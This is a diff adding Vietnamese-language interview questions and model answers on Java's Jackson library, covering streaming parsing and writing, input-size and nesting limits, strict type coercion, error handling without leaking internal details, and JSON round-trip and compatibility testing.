+          **2. Cơ chế kết hợp `JsonParser` với `ObjectMapper.readValue` từng phần tử:**
+          - **Không nạp `String` hay `byte[]` toàn file:** Luôn truyền `InputStream` hoặc `File` vào `mapper.createParser(inputStream)`.
+          - **Duyệt token định vị tới mảng đích:** Kiểm tra `nextToken()` tìm trường `"items"`, xác nhận `START_ARRAY`, rồi lặp `while (parser.nextToken() == JsonToken.START_OBJECT)`.
+          - **Hybrid Binding:** Gọi `ItemDto item = mapper.readValue(parser, ItemDto.class)` để Jackson chỉ dựng 1 object `ItemDto` hiện hành, xử lý xong bỏ tham chiếu cho GC thu hồi ngay; các trường lớn không quan tâm gọi `parser.skipChildren()`.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          try (JsonParser p = mapper.createParser(inputStream)) {
+              if (p.nextToken() == JsonToken.START_ARRAY) {
+                  while (p.nextToken() == JsonToken.START_OBJECT) {
+                      OrderItem item = mapper.readValue(p, OrderItem.class);
+                      processAndDiscard(item); // Chi giu 1 item trong RAM tai mot thoi diem
+                  }
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gọi `mapper.readTree(p)` trên node gốc hoặc quên `parser.skipChildren()` khi gặp object lồng nhau cần bỏ qua":** Nếu gặp một `START_OBJECT`/`START_ARRAY` lồng nhau mà bạn không muốn đọc và chỉ gọi `p.nextToken()` một bước, vòng lặp sẽ đi sâu vào bên trong object con đó và hiểu nhầm các khóa con là khóa của lớp cha! Luôn gọi `p.skipChildren()` khi bỏ qua một nhánh phức hợp.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ tổ chức ghi một luồng dữ liệu lớn bằng JsonGenerator để không tạo chuỗi JSON khổng lồ ra sao?"
+        knowledge: "Cơ chế ghi tuần tự của JsonGenerator: mở đầu mảng/đối tượng (writeStartArray/writeStartObject), xuất từng bản ghi trực tiếp ra OutputStream/Writer (writePOJO hoặc writeField) và flush định kỳ để truyền tải luồng dữ liệu lớn không tốn bộ nhớ trung gian."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi khởi tạo **`JsonGenerator`** gắn thẳng vào `OutputStream` (ví dụ `ServletOutputStream` hoặc `BufferedOutputStream`), ghi mở mảng bằng `writeStartArray()`, sau đó lặp qua từng batch/cursor bản ghi từ DB để gọi `gen.writePOJO(item)` (hoặc các hàm `write*Field`), flush định kỳ và đóng bằng `writeEndArray()` mà không tạo bất kỳ `List` hay `String` khổng lồ nào trong RAM.
+
+          **2. Quy trình ghi luồng JSON lớn với `JsonGenerator`:**
+          - **Truyền `OutputStream` trực tiếp:** Không dùng `StringWriter` hay `ByteArrayOutputStream` (vẫn tích tụ toàn bộ dữ liệu vào bộ nhớ!).
+          - **Đọc nguồn theo luồng (DB Cursor / Stream):** Kết hợp `Stream<OrderDto>` hoặc phân trang cursor để tải từng lô nhỏ từ DB rồi ghi ngay ra `JsonGenerator`.
+          - **Flush hợp lý:** Jackson dùng bộ đệm nội bộ 8KB/32KB, tự flush ra `OutputStream`; có thể gọi `gen.flush()` theo mỗi batch (ví dụ mỗi 1.000 bản ghi) khi stream HTTP chunked dài.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          try (JsonGenerator gen = mapper.createGenerator(outputStream, JsonEncoding.UTF8)) {
+              gen.writeStartObject();
+              gen.writeArrayFieldStart("orders");
+              try (Stream<OrderExportDto> stream = orderRepo.streamAllForExport()) {
+                  stream.forEach(item -> writeUnchecked(gen, item)); // ben trong goi gen.writePOJO(item)
+              }
+              gen.writeEndArray();
+              gen.writeEndObject();
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gọi `mapper.createGenerator(outputStream)` nhưng quên đăng ký `ObjectMapper` làm `ObjectCodec` hoặc dùng trực tiếp `JsonFactory.createGenerator`":** Nếu tạo `JsonGenerator` từ `new JsonFactory()` thay vì `mapper.createGenerator(...)`, khi gọi `gen.writePOJO(item)` sẽ ném `IllegalStateException: No ObjectCodec defined for the generator`! Luôn tạo generator từ `mapper.createGenerator(...)` (hoặc gọi `setCodec(mapper)`).
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ đánh giá khi nào nên dùng Jackson Streaming API thay cho ObjectMapper Databind dựa trên bộ nhớ và độ phức tạp mã như thế nào?"
+        knowledge: "Đánh đổi giữa Streaming API (hiệu năng cao nhất, bộ nhớ tối thiểu, phù hợp file/stream khổng lồ nhưng mã xử lý trạng thái token dài và dễ lỗi) với ObjectMapper Databind (ngắn gọn, an toàn kiểu, phù hợp payload vừa và nhỏ)."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi luôn ưu tiên **`ObjectMapper` Databind** cho 90% tác vụ API/JSON vừa và nhỏ nhờ code ngắn gọn, an toàn kiểu và hỗ trợ validation; chỉ chuyển sang **Streaming API (`JsonParser`/`JsonGenerator`)** (hoặc mô hình Hybrid `JsonParser` + `readValue` từng phần tử) khi kích thước payload lớn đe dọa heap RAM (`OOM`), độ trễ nhạy cảm từng micro-giây hoặc cần xuất/nhập hàng triệu bản ghi.
+
+          **2. Bảng đánh đổi giữa Streaming API, Hybrid và Databind:**
+
+          | Tiêu chí | `ObjectMapper` Databind | Hybrid (`JsonParser` + `readValue(p, Item.class)`) | Pure Streaming (`JsonParser` / `JsonGenerator`) |
+          | :--- | :--- | :--- | :--- |
+          | **Bộ nhớ Heap** | `O(N)` — giữ toàn bộ đồ thị object | `O(1)` theo từng phần tử mảng | `O(1)` tối thiểu (gần như 0 allocation trung gian) |
+          | **Độ phức tạp mã** | Rất thấp (1–3 dòng) | Trung bình (duyệt mảng ngoài, bind object trong) | Cao (tự viết state machine xử lý từng token) |
+          | **An toàn & Bảo trì** | Cao, hỗ trợ annotation & validation | Cao cho phần tử DTO | Dễ sai sót khi JSON thêm/đổi cấu trúc hoặc thứ tự trường |
+
+          **3. Ví dụ minh họa cụ thể:**
+          - API REST nhận đơn hàng `2 KB` → dùng `ObjectMapper` Databind.
+          - Job export/import tệp `500 MB` chứa 2 triệu giao dịch → dùng **Hybrid Streaming** (mở `JsonParser`/`JsonGenerator` ở vòng lặp mảng ngoài, bind từng `TransactionDto` đơn lẻ bên trong).
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "tự viết Pure Streaming state machine cho một payload chỉ 50 KB để 'tối ưu sớm'":** Code dài hàng trăm dòng, khó đọc, và nếu producer đảo thứ tự hai khóa trong JSON object (vốn hoàn toàn hợp lệ theo RFC 8259!), code streaming giả định thứ tự trường cố định sẽ bị lỗi ngay!
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ kiểm tra việc đóng stream, parser và generator đúng vòng đời khi gặp ngoại lệ ra sao?"
+        knowledge: "Quản lý vòng đời tài nguyên I/O với try-with-resources cho InputStream/OutputStream, JsonParser và JsonGenerator, kết hợp cấu hình JsonGenerator/JsonParser.Feature.AUTO_CLOSE_TARGET/AUTO_CLOSE_SOURCE khi stream được quản lý bởi lớp ngoài."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi luôn bọc `JsonParser` và `JsonGenerator` trong **`try-with-resources`** để bảo đảm đóng giải phóng buffer và luồng I/O ngay cả khi có ngoại lệ, đồng thời kiểm soát rõ cờ **`AUTO_CLOSE_SOURCE` / `AUTO_CLOSE_TARGET`** khi luồng `InputStream`/`OutputStream` bên dưới thuộc quyền sở hữu của container (như `ServletOutputStream` hoặc `ZipOutputStream` nhiều entry).
+
+          **2. Quy tắc quản lý vòng đời I/O trong Jackson:**
+          - **Luôn dùng `try-with-resources`:** Đảm bảo `close()` luôn chạy để giải phóng bộ đệm `BufferRecycler` và đóng file descriptor khi parse lỗi giữa chừng.
+          - **Phân biệt quyền sở hữu stream (`AUTO_CLOSE_*`):**
+            - Mặc định Jackson bật `AUTO_CLOSE_SOURCE = true` và `AUTO_CLOSE_TARGET = true`: gọi `parser.close()`/`generator.close()` sẽ **đóng luôn** `InputStream`/`OutputStream` gốc!
+            - Khi ghi nhiều JSON vào cùng một `ZipOutputStream` (hoặc NDJSON / HTTP response quản lý bởi framework), phải **tắt `AUTO_CLOSE_TARGET`** (và `FLUSH_PASSED_TO_STREAM` nếu cần) để đóng `JsonGenerator` mà không đóng nhầm `ZipOutputStream`!
+          - **Kiểm tra trong Unit Test:** Dùng `FilterInputStream`/`FilterOutputStream` ghi nhận cờ `closed == true` và kiểm chứng ngay cả khi ném `JsonParseException` giữa luồng, `close()` vẫn được gọi đúng 1 lần.
+
+          **3. Ví dụ minh họa cụ thể (ghi JSON vào entry của `ZipOutputStream`):**
+          ```java
+          JsonGenerator gen = mapper.createGenerator(zipOut, JsonEncoding.UTF8)
+              .configure(JsonGenerator.Feature.AUTO_CLOSE_TARGET, false);
+          try (gen) {
+              mapper.writeValue(gen, entryPayload);
+          } // Dong generator (flush buffer), KHONG dong zipOut de ghi tiep entry sau!
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gọi `mapper.writeValue(zipOut, obj)` nhiều lần trên cùng `ZipOutputStream`":** Vì `ObjectMapper.writeValue(OutputStream, ...)` mặc định tự tạo `JsonGenerator` với `AUTO_CLOSE_TARGET = true` và đóng luôn `zipOut` ngay sau lần gọi đầu tiên, lần `zipOut.putNextEntry(...)` thứ hai sẽ ném `IOException: Stream closed`!
+        readmeRelated:
+          anchorList: []
+  - groupID: 9
+    groupName: "Bảo vệ đầu vào, kiểm soát ép kiểu và xử lý lỗi"
+    questions:
+      - index: 0
+        question: "Bạn sẽ giới hạn kích thước chuỗi, độ sâu lồng nhau và độ dài đầu vào để giảm rủi ro từ JSON không đáng tin cậy như thế nào?"
+        knowledge: "Cơ chế bảo vệ tài nguyên của Jackson (StreamReadConstraints): cấu hình giới hạn độ sâu lồng nhau (maxNestingDepth), độ dài chuỗi (maxStringLength), độ dài số (maxNumberLength), kích thước tên trường và tổng dung lượng payload trước khi parse."
+        answer: |
+          **1. Trả lời trực diện:**
+          Từ Jackson 2.15+, tôi cấu hình **`StreamReadConstraints`** trực tiếp trên `JsonFactory` / `JsonMapper.builder()` để áp đặt trần cứng cho **độ sâu lồng nhau (`maxNestingDepth`)**, **độ dài chuỗi (`maxStringLength`)**, **độ dài số (`maxNumberLength`)** và **tổng kích thước tài liệu (`maxDocumentLength`)**, kết hợp giới hạn body size ở tầng Web/HTTP server trước khi dữ liệu chạm vào Jackson.
+
+          **2. Các ngưỡng bảo vệ của `StreamReadConstraints` (Jackson 2.15+):**
+          - **`maxNestingDepth` (mặc định 1000):** Chặn tấn công JSON lồng sâu `[[[[...` gây `StackOverflowError` khi đệ quy `JsonNode` hoặc DTO. Có thể siết xuống `100–200` cho REST API thông thường.
+          - **`maxStringLength` (mặc định 20 triệu chars trong 2.15.2+):** Ngăn một trường string khổng lồ làm cạn heap RAM (có thể hạ xuống `1_000_000` cho API JSON thường hoặc nâng có kiểm soát nếu chứa base64 lớn).
+          - **`maxNumberLength` (mặc định 1000 chars):** Chặn tấn công parse số `BigInteger`/`BigDecimal` dài hàng triệu chữ số gây treo CPU (`O(n^2)` khi chuyển đổi cơ số).
+          - **`maxNameLength` & `maxDocumentLength`:** Giới hạn độ dài khóa object và tổng byte đọc từ một tài liệu JSON.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          StreamReadConstraints constraints = StreamReadConstraints.builder()
+              .maxNestingDepth(100)
+              .maxStringLength(512_000)
+              .maxNumberLength(100)
+              .maxDocumentLength(2_000_000)
+              .build();
+
+          JsonFactory factory = JsonFactory.builder().streamReadConstraints(constraints).build();
+          ObjectMapper hardenedMapper = JsonMapper.builder(factory).build();
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "chỉ giới hạn kích thước HTTP request ở Nginx nhưng đọc file nén (gzip) hoặc thông điệp nội bộ không kiểm tra `StreamReadConstraints`":** Một tệp JSON gzip chỉ 50 KB bung ra có thể chứa chuỗi dài 50 MB hoặc lồng sâu 10.000 cấp! Luôn cấu hình cả Bounded Decompression lẫn `StreamReadConstraints`.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ kiểm soát việc ép kiểu tự động từ chuỗi sang số hoặc boolean để tránh chấp nhận dữ liệu sai hợp đồng ra sao?"
+        knowledge: "Kiểm soát ép kiểu ngầm (Type Coercion) bằng CoercionConfig và các feature như ALLOW_COERCION_OF_SCALARS / MapperFeature: chặn chuyển đổi ngầm từ chuỗi '123' sang int, số sang boolean hoặc chuỗi rỗng sang null/POJO khi cần hợp đồng kiểu chặt chẽ."
+        answer: |
+          **1. Trả lời trực diện:**
+          Mặc định Jackson khá dễ dãi khi ép kiểu ngầm (nhận `"123"` vào `int`, `1` vào `boolean`, hoặc `""` thành `null` cho object). Để cưỡng chế hợp đồng kiểu chặt chẽ, tôi sử dụng **`CoercionConfig` (Jackson 2.12+)** kết hợp tắt **`MapperFeature.ALLOW_COERCION_OF_SCALARS`** để từ chối mọi ép kiểu sai loại ngay lúc deserialize.
+
+          **2. Bảng kiểm soát các trường hợp ép kiểu ngầm nguy hiểm:**
+
+          | Đầu vào JSON → Kiểu Java | Mặc định Jackson | Cấu hình siết chặt khuyến nghị |
+          | :--- | :--- | :--- |
+          | `"123"` (String) → `int`/`long` | **Cho phép** (ép chuỗi sang số) | Tắt `MapperFeature.ALLOW_COERCION_OF_SCALARS` → `CoercionAction.Fail` |
+          | `1` / `"true"` → `boolean` | **Cho phép** (`1 -> true`) | `withCoercionConfig(LogicalType.Boolean, cfg -> cfg.setCoercion(CoercionInputShape.Integer, CoercionAction.Fail))` |
+          | `12.9` (Float) → `int` | **Cắt phần thập phân thành `12`!** | Tắt `DeserializationFeature.ACCEPT_FLOAT_AS_INT` → ném lỗi ngay! |
+          | `""` (Empty string) → POJO / Enum / Integer | `ACCEPT_EMPTY_STRING_AS_NULL_OBJECT` (nếu bật) | Đặt `CoercionInputShape.EmptyString` → `CoercionAction.Fail` (trừ khi cố ý) |
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          ObjectMapper strictTypeMapper = JsonMapper.builder()
+              .disable(MapperFeature.ALLOW_COERCION_OF_SCALARS)
+              .disable(DeserializationFeature.ACCEPT_FLOAT_AS_INT)
+              .withCoercionConfigDefaults(cfg ->
+                  cfg.setCoercion(CoercionInputShape.EmptyString, CoercionAction.Fail))
+              .build();
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy kinh điển `DeserializationFeature.ACCEPT_FLOAT_AS_INT` (mặc định `true` trong Jackson!):** Nếu trường Java là `int quantity` mà client gửi `{"quantity": 1.9}`, Jackson mặc định **cắt cụt phần lẻ thành `1`** mà không báo bất kỳ lỗi nào! Với API tài chính/đơn hàng, bắt buộc phải tắt `ACCEPT_FLOAT_AS_INT`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ phân biệt lỗi cú pháp JSON, lỗi ánh xạ kiểu và lỗi xác thực nghiệp vụ trong cách phản hồi API như thế nào?"
+        knowledge: "Phân tầng phân loại ngoại lệ khi nhận đầu vào REST/messaging: JsonParseException (lỗi cú pháp JSON -> 400 Bad Request), DatabindException/MismatchedInputException/InvalidFormatException (sai kiểu/trường -> 400 kèm tên trường lỗi) và lỗi Bean Validation/nghiệp vụ."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi tách rõ 3 tầng ngoại lệ trong Global Exception Handler để trả thông điệp và mã lỗi chính xác cho client: **(1) `JsonParseException` (cú pháp JSON vỡ → `400 MALFORMED_JSON`)**, **(2) `DatabindException` / `InvalidFormatException` / `UnrecognizedPropertyException` (sai kiểu/tên trường schema → `400 INVALID_INPUT_TYPE` kèm field path)**, và **(3) Bean Validation / Domain Exception (`400`/`422` kèm danh sách vi phạm nghiệp vụ)**.
+
+          **2. Bảng phân tầng ngoại lệ Jackson & Cách phản hồi API:**
+
+          | Tầng lỗi | Ngoại lệ cụ thể | HTTP Status & Error Code | Thông tin trả cho Client |
+          | :--- | :--- | :--- | :--- |
+          | **1. Cú pháp JSON hỏng** | `JsonParseException` (thiếu ngoặc `}`, sai dấu phẩy, chuỗi chưa đóng) | `400` / `MALFORMED_JSON` | Báo vị trí dòng/cột lỗi cú pháp (không dump payload nhạy cảm) |
+          | **2. Ánh xạ kiểu / Schema** | `InvalidFormatException`, `MismatchedInputException`, `UnrecognizedPropertyException` | `400` / `TYPE_MISMATCH` hoặc `UNKNOWN_FIELD` | Trả đường dẫn field (`items[0].qty`) và kiểu hợp lệ kỳ vọng |
+          | **3. Xác thực & Nghiệp vụ** | `MethodArgumentNotValidException`, Domain exception | `400` hoặc `422` / `VALIDATION_FAILED` | Mảng `violations` cho từng trường vi phạm ràng buộc |
+
+          **3. Ví dụ minh họa cụ thể (trong Spring `@RestControllerAdvice` xử lý `HttpMessageNotReadableException`):**
+          ```java
+          Throwable cause = ex.getCause();
+          if (cause instanceof InvalidFormatException ife) {
+              return problem(400, "INVALID_FIELD_TYPE", toFieldPath(ife.getPath()), "Gia tri khong dung kieu");
+          } else if (cause instanceof JsonParseException) {
+              return problem(400, "MALFORMED_JSON", null, "Cu phap JSON khong hop le");
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "in thẳng `ex.getMessage()` của Jackson ra HTTP response":** Thông báo thô của Jackson thường chứa tên package/class Java nội bộ đầy đủ (như `Cannot deserialize value of type com.example.internal.OrderDto$Status from String ...`), vừa khó hiểu với người dùng cuối vừa làm lộ cấu trúc mã nguồn (Information Disclosure).
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Bạn sẽ xử lý đường dẫn thuộc tính trong thông tin lỗi Jackson để hỗ trợ gỡ lỗi mà không lộ dữ liệu nhạy cảm như thế nào?"
+        knowledge: "Khai thác JacksonException.getPath() (Reference list tạo đường dẫn trường dạng items[2].price) để trả thông báo vị trí lỗi rõ ràng cho client mà không in nguyên giá trị nhạy cảm hay chi tiết lớp Java nội bộ (stack trace/class name) từ JsonMappingException."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi duyệt danh sách **`DatabindException.getPath()`** (`List<JsonMappingException.Reference>`) để tự dựng lại **đường dẫn thuộc tính sạch dạng `items[2].price`** (thân thiện cho client và lập trình viên gỡ lỗi), tuyệt đối **không** trả nguyên văn `ex.getOriginalMessage()` (vốn chứa tên class Java nội bộ và đôi khi dính giá trị đầu vào nhạy cảm).
+
+          **2. Cách trích xuất đường dẫn sạch từ `getPath()`:**
+          - Mỗi phần tử `Reference` trong `ex.getPath()` chứa `ref.getFieldName()` (nếu là object property) hoặc `ref.getIndex()` (nếu là phần tử mảng `>= 0`).
+          - Tự ghép thành chuỗi chuẩn như `shippingAddress.postalCode` hoặc `lines[1].unitPrice` mà không chạm vào `ref.getFrom()` (object gốc) hay tên class Java.
+          - Nếu lỗi rơi vào trường nhạy cảm (nằm trong danh sách `password`, `token`, `cardNumber`, `pin`), chỉ trả `field` + `code` (`INVALID_FORMAT`) và **không bao giờ** nhúng `ife.getValue()` vào response hay log!
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          public static String formatCleanPath(List<JsonMappingException.Reference> path) {
+              StringBuilder sb = new StringBuilder();
+              for (var ref : path) {
+                  if (ref.getFieldName() != null) {
+                      if (sb.length() > 0) sb.append('.');
+                      sb.append(ref.getFieldName());
+                  } else if (ref.getIndex() >= 0) {
+                      sb.append('[').append(ref.getIndex()).append(']');
+                  }
+              }
+              return sb.toString(); // Vi du: "lines[2].quantity"
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "gọi `InvalidFormatException.getValue()` in vào log/response cho mọi trường hợp":** Nếu client gửi sai định dạng hoặc sai độ dài cho trường `pinCode` hay `secretToken`, việc ghi `Invalid value '123456' at field 'pinCode'` sẽ làm lộ mật khẩu/PIN ra hệ thống log tập trung! Luôn kiểm tra redaction trước khi log giá trị thô.
+        readmeRelated:
+          anchorList: []
+  - groupID: 10
+    groupName: "Kiểm thử, chẩn đoán, tối ưu hiệu năng và nâng cấp"
+    questions:
+      - index: 0
+        question: "Bạn sẽ kiểm tra các trường hợp null, collection rỗng, chuỗi Unicode và tên thuộc tính đặc biệt trong một bộ kiểm thử Jackson ra sao?"
+        knowledge: "Thiết kế bộ test biên cho Jackson: kiểm tra trường vắng mặt vs null vs rỗng, collection rỗng vs null, ký tự Unicode/emoji/thoát ký tự đặc biệt, số biên BigDecimal/Long và khóa có khoảng trắng hoặc ký tự đặc biệt."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi thiết kế một bộ test biên chuẩn hóa chạy trên **chính `ObjectMapper` cấu hình sản xuất** (không dùng `new ObjectMapper()` trong test), kiểm chứng cả hai chiều serialize và deserialize qua 4 nhóm biên hay gãy nhất: **vắng mặt vs `null` vs `""`/`[]`**, **Unicode/emoji & escape characters**, **số lớn/tiền tệ**, và **tên khóa JSON đặc biệt**.
+
+          **2. Bốn nhóm ca biên bắt buộc trong bộ test Jackson:**
+          - **Null / Absent / Empty:** Phân biệt `{"tags": null}` vs `{}` vs `{"tags": []}` (đảm bảo `tags` không bị biến thành `null` khi DTO cần danh sách rỗng, và `@JsonInclude` không xóa nhầm `[]` hay `0`).
+          - **Unicode & Escape:** Tên tiếng Việt có dấu (NFC/NFD), emoji 4-byte (`"😀"`), dấu nháy kép `"`, backslash `\`, xuống dòng `\n` và ký tự điều khiển.
+          - **Số biên & Tiền tệ:** `Long.MAX_VALUE`, `BigDecimal("10.00")` (kiểm tra scale và plain string), giá trị `0.00`.
+          - **Tên thuộc tính đặc biệt:** Khóa có dấu gạch dưới, viết tắt (`eKYC`, `iOS`), khóa trùng lặp (phải bị từ chối nếu bật `STRICT_DUPLICATE_DETECTION`), và thuộc tính lạ.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          @ParameterizedTest
+          @ValueSource(strings = {"{}", "{\"tags\":null}", "{\"tags\":[]}"})
+          void shouldHandleNullAbsentAndEmptyCollectionsConsistently(String json) throws Exception {
+              OrderViewDto dto = prodMapper.readValue(json, OrderViewDto.class);
+              assertThat(dto.tags()).isNotNull(); // Nho @JsonSetter(nulls = Nulls.AS_EMPTY)
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "khởi tạo `new ObjectMapper()` riêng bên trong `@Test` thay vì dùng đúng `ObjectMapper` của ứng dụng":** Bài test sẽ xanh trên `ObjectMapper` mặc định trong khi production fail vì thiếu `JavaTimeModule`, khác `NamingStrategy` hoặc khác cờ `FAIL_ON_UNKNOWN_PROPERTIES`! Trong Spring Boot, hãy dùng `@JsonTest` hoặc inject `ObjectMapper` từ factory chung.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        question: "Bạn sẽ thiết kế kiểm thử round-trip để phát hiện trường nào bị mất, bị đổi kiểu hoặc bị làm tròn sai sau khi đọc ghi JSON như thế nào?"
+        knowledge: "Kỹ thuật kiểm thử Round-Trip (POJO -> JSON -> POJO và JSON -> POJO -> JSON): kiểm chứng không mất dữ liệu (lossless), không sai lệch kiểu số/múi giờ/độ chính xác BigDecimal, và khớp snapshot JSON hợp đồng đã cam kết."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi kiểm thử **Round-Trip hai chiều** (`POJO → JSON → POJO'` và `Golden JSON → POJO → JSON'`) để đối chiếu từng trường sau khôi phục: phát hiện trường bị rơi mất do thiếu setter/constructor, `Instant` bị mất nano giây, `BigDecimal` bị đổi scale, hoặc `OffsetDateTime` bị đổi múi giờ.
+
+          **2. Hai vòng kiểm thử Round-Trip bổ trợ cho nhau:**
+          - **Vòng 1 (`POJO -> JSON -> POJO'`):** Tạo DTO với giá trị biên không mặc định ở **mọi trường** (không để `0`, `false`, `null`, tránh che lỗi thiếu trường!). Serialize ra JSON rồi deserialize lại thành `restored`, sau đó so sánh bằng `assertThat(restored).usingRecursiveComparison().isEqualTo(original)` (hoặc so sánh `BigDecimal` bằng `compareTo` nếu hợp đồng không giữ trailing zero).
+          - **Vòng 2 (`Golden JSON -> POJO -> JSON'`):** Đọc JSON mẫu chuẩn (golden fixture) thành POJO rồi serialize ngược lại thành `JsonNode` và so sánh `assertThat(actualTree).isEqualTo(expectedTree)` (so sánh cây `JsonNode` không phụ thuộc thứ tự khóa object).
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          String json = prodMapper.writeValueAsString(original);
+          PaymentDto restored = prodMapper.readValue(json, PaymentDto.class);
+          assertThat(restored)
+              .usingRecursiveComparison()
+              .withComparatorForType(BigDecimal::compareTo, BigDecimal.class)
+              .isEqualTo(original);
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "so sánh hai chuỗi JSON bằng `assertEquals(expectedJson, actualJson)`":** Khi nâng cấp Jackson hoặc thay đổi thứ tự field trong DTO, thứ tự khóa trong JSON object có thể đổi (`{"a":1,"b":2}` → `{"b":2,"a":1}`), làm test đỏ oan dù dữ liệu ngữ nghĩa giống hệt nhau! Luôn so sánh qua `mapper.readTree(...)` (cây `JsonNode`).
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        question: "Bạn sẽ xây dựng kiểm thử tương thích giữa phiên bản DTO cũ và mới khi thay đổi schema JSON như thế nào?"
+        knowledge: "Kiểm thử tương thích hợp đồng (Backward & Forward Compatibility Tests): giữ lại các fixture JSON từ phiên bản cũ để đọc bằng DTO mới (backward), và kiểm tra payload do DTO mới xuất ra khi đọc bằng DTO cũ có ignoreUnknown (forward)."
+        answer: |
+          **1. Trả lời trực diện:**
+          Tôi lưu lại các **bộ JSON fixture lịch sử theo từng phiên bản (`v1_sample.json`, `v2_sample.json`)** trong `src/test/resources/contracts/`, sau đó chạy bộ test 2 chiều: **(1) Backward test** (dùng DTO mới nhất đọc lại tất cả JSON cũ) và **(2) Forward test** (dùng bản mô phỏng DTO cũ có `ignoreUnknown` đọc JSON mới xuất ra từ DTO hiện tại).
+
+          **2. Quy trình kiểm thử tương thích khi tiến hóa DTO:**
+          - **Kho lưu trữ Golden Fixtures theo phiên bản:** Mỗi khi phát hành schema/DTO mới, giữ nguyên không sửa các file `order_v1.json`, `order_v2.json` trong thư mục test (coi như hợp đồng bất biến đã từng chạy ngoài production).
+          - **Kiểm tra Backward Compatibility:** DTO v3 phải đọc thành công `order_v1.json` và `order_v2.json`, các trường mới vắng mặt phải nhận giá trị mặc định an toàn (không ném `MissingKotlinParameterException`/`MismatchedInputException`).
+          - **Kiểm tra Forward Compatibility:** Serialize `OrderV3` thành JSON, sau đó deserialize vào snapshot cấu trúc `OrderV1` (cấu hình tolerant reader) để bảo đảm không có thay đổi kiểu dữ liệu hay xóa/đổi tên trường nào làm vỡ consumer cũ.
+
+          **3. Ví dụ minh họa cụ thể:**
+          ```java
+          @ParameterizedTest
+          @ValueSource(strings = {"/contracts/order_v1.json", "/contracts/order_v2.json"})
+          void currentDtoMustReadAllHistoricalPayloads(String resourcePath) throws Exception {
+              try (InputStream is = getClass().getResourceAsStream(resourcePath)) {
+                  OrderV3Dto dto = prodMapper.readValue(is, OrderV3Dto.class);
+                  assertThat(dto.orderId()).isNotBlank();
+              }
+          }
+          ```
+
+          **4. Lưu ý thực tế & Bẫy phỏng vấn:**
+          - **Bẫy "sửa luôn file fixture cũ `order_v1.json` cho khớp với DTO mới sau khi thay đổi schema":** Sửa file fixture cũ sẽ xóa sạch bằng chứng kiểm tra tương thích ngược! Chỉ được phép *thêm* fixture mới (`order_v3.json`), tuyệt đối không sửa nội dung các fixture lịch sử đã phát hành.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        question: "Khi JSON có tham chiếu vòng hoặc đối tượng cùng được tham chiếu từ nhiều nơi, bạn sẽ chọn cơ chế biểu diễn nào và kiểm tra hệ quả ra sao?"
+        knowledge: "Xử lý đồ thị đối tượng có tham chiếu vòng hoặc tham chiếu lặp: phân biệt @JsonManagedReference/@JsonBackReference (quan hệ cha-con 1 chiều xuất JSON), @JsonIdentityInfo (gắn ID tham chiếu cho đồ thị thực sự) và @JsonIgnore, kèm kiểm tra tác động lên consumer JSON."
+        answer: |
+          **1. Trả lời trực diện:**
+          JSON chuẩn là cấu trúc cây chứ không có con trỏ đồ thị như Java, nên gặp tham chiếu vòng Jackson sẽ ném `StackOverflowError` / `InvalidDefinitionException`. Giải pháp ưu tiên nhất là **tách DTO phẳng theo ngữ cảnh API**; nếu buộc phải serialize trực tiếp đồ thị thực thể, tôi chọn **`@JsonManagedReference` / `@JsonBackReference`** cho quan hệ cha–con hoặc **`@JsonIdentityInfo`** cho đồ thị đa tham chiếu (nhưng phải kiểm tra kỹ khả năng đọc của consumer).
+
+          **2. Bảng so sánh các cơ chế xử lý tham chiếu vòng & đa tham chiếu:**
+
+          | Cơ chế | Cách xuất ra JSON | Trường hợp dùng | Hệ quả với Consumer |
+          | :--- | :--- | :--- | :--- |
+          | **Tách DTO phẳng (Khuyến nghị)** | Cha chứa `List<ChildSummaryDto>` giữ `parentId` thay vì object cha | Mọi REST API & Messaging DTO | Sạch sẽ, dễ hiểu với mọi ngôn ngữ (JS/Python/Go) |
+          | **`@JsonManagedReference` + `@JsonBackReference`** | Xuất chiều cha→con; bỏ qua chiều con→cha khi serialize, tự nối lại khi deserialize | Quan hệ cây cha–con 1–N đơn giản | Consumer không thấy object cha lồng trong con (nếu cần phải xuất thêm `parentId`) |
